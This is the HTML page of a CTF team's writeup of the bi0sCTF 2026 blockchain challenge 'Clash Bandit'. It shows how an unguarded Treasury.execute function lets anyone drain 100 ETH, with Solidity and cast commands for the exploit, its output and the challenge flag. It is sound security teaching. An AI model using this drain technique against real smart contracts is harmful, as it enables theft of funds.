@@ -1,0 +1,305 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Clash Bandit · bi0sCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="A pile of ERC-7579 machinery (executor whitelist, commit/apply config, nonces, ERC-1271 with an EIP-2 malleability guard, a reentrancy flag) hides the real bug: Treasury.execute has no guard, so any user can escalate to executor and drain the module's funds." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/clash-bandit.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Clash Bandit · bi0sCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="A pile of ERC-7579 machinery (executor whitelist, commit/apply config, nonces, ERC-1271 with an EIP-2 malleability guard, a reentrancy flag) hides the real bug: Treasury.execute has no guard, so any user can escalate to executor and drain the module's funds.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/clash-bandit.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=9facc322" />
+<link rel="stylesheet" href="../css/pages.css?v=6cd80d54" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>Clash Bandit</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>Clash Bandit</h1>
+        <p class="wu-deck">ERC-7579 theatre hiding one unguarded Treasury.execute</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>Blockchain</dd></div>
+          <div><dt>Difficulty</dt><dd>Medium for us<span class="meta" title="A lot of ERC-7579 machinery dresses up a single missing access check on the withdrawal path; spotting which guard is absent takes reading, but the exploit is one call.">Rated by team</span></dd></div>
+          
+        </dl>
+        <section class="chall" aria-labelledby="chall-h">
+          <h2 class="sech" id="chall-h">The challenge</h2>
+          <div class="chall-desc"><p>A treasury system manages operating funds through an installed execution module.
+The system&#39;s owner has configured a set of authorized executors and users.
+Your objective is to recover the operating funds held by the execution module.</p>
+</div>
+          <dl class="chall-facts"><div><dt>Author</dt><dd>sarayu</dd></div><div class="chall-files"><dt>File</dt><dd><ul><li><code>Clash-Bandit-Handout.zip</code></li></ul></dd></div><div><dt>Instance</dt><dd>Live instance<span class="meta">Offline since the event ended</span></dd></div></dl>
+        </section>
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>A pile of ERC-7579 machinery (executor whitelist, commit/apply config, nonces, ERC-1271 with an EIP-2 malleability guard, a reentrancy flag) hides the real bug: Treasury.execute has no guard, so any user can escalate to executor and drain the module's funds.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      <section id="path" data-spoil="solution">
+        <div class="path-h"><h2 class="sech">Attack path</h2><p class="muted small">Follow the route from first look to the flag. Select a stop to jump to that section.</p></div>
+        <ol class="route route-h" style="--n:3">
+          <li><a class="stop" href="#the-bug" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">1</text></svg><span class="lbl">The bug</span></a></li>
+          <li><a class="stop" href="#setup-state" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">2</text></svg><span class="lbl">Setup state</span></a></li>
+          <li><a class="stop" href="#exploit" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">3</text></svg><span class="lbl">Exploit</span></a></li>
+        </ol>
+      </section>
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<p>contract that funds a <code>Treasury</code> with 100 ETH through an <code>ExecutionModule</code>.
+<strong>Objective (from <code>isSolved</code>):</strong> make <code>player.balance &gt; 100 ether</code>.
+<strong>Stack:</strong> Foundry / Solidity <code>0.8.16</code>, three contracts modelling an ERC-7579
+account (<code>Treasury</code>), an installed executor module (<code>ExecutionModule</code>), and the
+<code>Setup</code> harness. 61 teams solved it; first blood at ~2 minutes.</p>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>The challenge dresses up a trivial bug in a lot of ERC-7579 machinery: an
+executor-only withdrawal path, a whitelist of <code>(executor, user)</code> pairs, a
+commit/apply permission-config scheme keyed by a <code>keccak256</code> hash, request
+nonces, an ERC-1271 <code>isValidSignature</code> with an EIP-2 malleability guard, and a
+<code>_locked</code> reentrancy flag. The flag text
+(<code>user escalate executor collision reentry</code>) hints at an intended chain through
+all of that.</p>
+<p>None of it matters. <code>Treasury.execute</code> is a sibling of <code>Treasury.executeFromExecutor</code>,
+but where <code>executeFromExecutor</code> gates the caller with
+<code>installedModules[MODULE_TYPE_EXECUTOR][msg.sender]</code>, <strong><code>execute</code> has no access
+control at all.</strong> It decodes an attacker-supplied <code>(target, value, data)</code> and
+performs <code>target.call{value: value}(data)</code> for anyone who calls it. Since the
+<code>Treasury</code> holds the 100 ETH, one call forwards the whole balance to the player.</p>
+<h2 id="the-bug"><a class="wu-anchor" href="#the-bug" aria-hidden="true">#</a>The bug</h2>
+<p>From <code>src/Treasury.sol</code>, the two execution entry points side by side:</p>
+<figure class="wu-code wu-code-output" data-lines="20">
+      <figcaption>
+        
+        <span class="wu-code-lang">solidity</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-solidity">// guarded: only an installed executor module may call this
+function executeFromExecutor(bytes32, bytes calldata executionCalldata) external payable {
+    if (_locked) revert Reentrancy();
+    if (!installedModules[MODULE_TYPE_EXECUTOR][msg.sender]) revert NotExecutor(); // &lt;- gate
+    (address target, uint256 value, bytes memory data) =
+        abi.decode(executionCalldata, (address, uint256, bytes));
+    ...
+}
+
+// UNGUARDED: callable by anyone
+function execute(bytes32, bytes calldata executionCalldata) external payable {
+    if (_locked) revert Reentrancy();
+    (address target, uint256 value, bytes memory data) =
+        abi.decode(executionCalldata, (address, uint256, bytes));
+    if (target == address(0)) revert ZeroAddress();
+    _locked = true;
+    (bool ok, ) = target.call{value: value}(data);   // arbitrary call, attacker-chosen
+    _locked = false;
+    require(ok, &quot;exec failed&quot;);
+}</code></pre>
+      
+    </figure><p><code>execute</code> is a raw &quot;call anything with any value&quot; primitive exposed to the world.
+The only checks are the reentrancy flag and <code>target != 0</code> — neither constrains
+<em>who</em> calls it or <em>where</em> the ETH goes.</p>
+<p>Everything else in the handout is a decoy funnelling you toward a harder path:</p>
+<ul>
+<li><code>withdraw</code> in <code>ExecutionModule</code> requires <code>msg.sender == tx.origin</code>, a
+<code>treasury.whitelisted(address(this), msg.sender)</code> entry, and routes through
+<code>executeFromExecutor</code> with a mandated <code>onFundsReceived</code> selector return — a
+whole dance that implies you must become whitelisted.</li>
+<li><code>applyPermissionConfig</code> lets anyone <em>apply</em> the owner&#39;s committed config (the
+hash is already set in <code>Setup</code>), which would install <code>ExecutionModule</code> as an
+executor and whitelist the player — the &quot;legit&quot; route to <code>withdraw</code>.</li>
+<li><code>withdrawFromRequest</code> temporarily flips <code>executeWhitelist</code> and leaves a
+reentrancy window (<code>req.to.call</code> before the flag is cleared) — the intended
+&quot;collision/reentry&quot; in the flag name.</li>
+</ul>
+<p>You can ignore all of it.</p>
+<h2 id="setup-state"><a class="wu-anchor" href="#setup-state" aria-hidden="true">#</a>Setup state</h2>
+<p><code>Setup</code> (<code>src/Setup.sol</code>) funds the treasury and leaves the player with the chain&#39;s
+default gas balance:</p>
+<figure class="wu-code wu-code-output" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">solidity</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-solidity">uint256 constant INITIAL_FUNDING = 100 ether;
+...
+(bool success,) = address(treasury).call{value: INITIAL_FUNDING}(&quot;&quot;);  // treasury = 100 ETH
+...
+function isSolved() public view returns (bool) {
+    return player.balance &gt; 100 ether;
+}</code></pre>
+      
+    </figure><p>Player starts with 1 ETH (anvil default). Draining the treasury&#39;s 100 ETH to the
+player gives ~101 ETH (gas is paid from the player&#39;s own ETH), clearing the
+<code>&gt; 100 ether</code> bar.</p>
+<h2 id="exploit"><a class="wu-anchor" href="#exploit" aria-hidden="true">#</a>Exploit</h2>
+<p>A single transaction, sent by the player, with <code>target = player</code>, <code>value = 100 ether</code>,
+<code>data = &quot;&quot;</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">solidity</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-solidity">treasury.execute(
+    bytes32(0),
+    abi.encode(player, uint256(100 ether), bytes(&quot;&quot;))
+);</code></pre>
+      
+    </figure><p>Driven with <code>cast</code> against the instance (connection details come from the
+<code>nc &lt;host&gt; &lt;port&gt;</code> launcher — option 1 for <code>setup</code> / <code>player</code> / <code>player_pk</code> /
+RPC, option 2 for the flag; the RPC is the same <code>host:port</code> over HTTP):</p>
+<figure class="wu-code" data-lines="12">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-built_in">export</span> PATH=<span class="hljs-string">&quot;<span class="hljs-variable">$HOME</span>/.foundry/bin:<span class="hljs-variable">$PATH</span>&quot;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">RPC=http://&lt;host&gt;:&lt;port&gt;</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">PK=&lt;player_pk&gt;</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">PLAYER=&lt;player&gt;</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">T=$(cast call &lt;setup&gt; <span class="hljs-string">&quot;treasury()(address)&quot;</span> --rpc-url <span class="hljs-variable">$RPC</span>)</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-comment"># executionCalldata = abi.encode(target, value, data)</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">EC=$(cast abi-encode <span class="hljs-string">&quot;f(address,uint256,bytes)&quot;</span> <span class="hljs-variable">$PLAYER</span> 100000000000000000000 0x)</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">cast send <span class="hljs-variable">$T</span> <span class="hljs-string">&quot;execute(bytes32,bytes)&quot;</span> \</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">  0x0000000000000000000000000000000000000000000000000000000000000000 \</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">  <span class="hljs-variable">$EC</span> --private-key <span class="hljs-variable">$PK</span> --rpc-url <span class="hljs-variable">$RPC</span></span></span></code></pre>
+      
+    </figure><p>Result:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">player bal: 100999969894897269682   # ~101 ETH
+isSolved():  true</code></pre>
+      
+    </figure><p>Then option 2 on the launcher returns the flag.</p>
+<h2 id="takeaways"><a class="wu-anchor" href="#takeaways" aria-hidden="true">#</a>Takeaways</h2>
+<ul>
+<li>When two near-identical functions differ, diff them line by line. The guard on
+<code>executeFromExecutor</code> is exactly the thing missing from <code>execute</code>; the entire
+&quot;install an executor → get whitelisted → reenter&quot; storyline exists to keep your
+eyes off the unguarded twin.</li>
+<li>A 2-minute first blood is itself a signal that the intended-looking path is a
+red herring — the fast solve was the unauthenticated <code>execute</code>, not the
+collision/reentrancy the flag text describes.</li>
+<li>Any externally callable function that performs <code>target.call{value}(data)</code> with
+caller-controlled arguments and no authorization is a full treasury drain.</li>
+</ul>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>bi0sctf{3z_us3r_3sc4L473_3x3cu70r_c0ll1510nr33n7rY}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">bi0sctf{3z_us3r_3sc4L473_3x3cu70r_c0ll1510nr33n7rY}</code></details>
+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="youre-not-my-type.html"><span class="wt">You're not my type</span><span class="ws">float truncation overdraft</span><span class="wb">A payment backend truncates the parsed amount with int(), so any sub-1-ether transfer passes the overdraft check from a zero balance while the full wei is settled.</span><span class="wm">Blockchain, platypwnies 2026</span></a></li>
+            <li><a href="platylocker.html"><span class="wt">PlatyLocker</span><span class="ws">private storage is still readable</span><span class="wb">A ransomware contract keeps the RSA private exponent in a 'private' storage slot; eth_getStorageAt reads it and the AES file key decrypts directly.</span><span class="wm">Blockchain, platypwnies 2026</span></a></li>
+            <li><a href="card-counting.html"><span class="wt">Card Counting</span><span class="ws">Mersenne Twister state recovery</span><span class="wb">The casino dealer leaks one full MT19937 word per hand through the dealt cards; 624 of them reconstruct the generator and every roulette spin becomes predictable.</span><span class="wm">Blockchain, platypwnies 2026</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from bi0sCTF 2026">
+          <a href="weeping-trees.html"><span>Previous</span><b>Weeping Trees</b></a>
+          <a href="micro-notes.html"><span>Next</span><b>Micro Notes</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#summary">Summary</a></li>
+            <li><a href="#the-bug">The bug</a></li>
+            <li><a href="#setup-state">Setup state</a></li>
+            <li><a href="#exploit">Exploit</a></li>
+            <li><a href="#takeaways">Takeaways</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
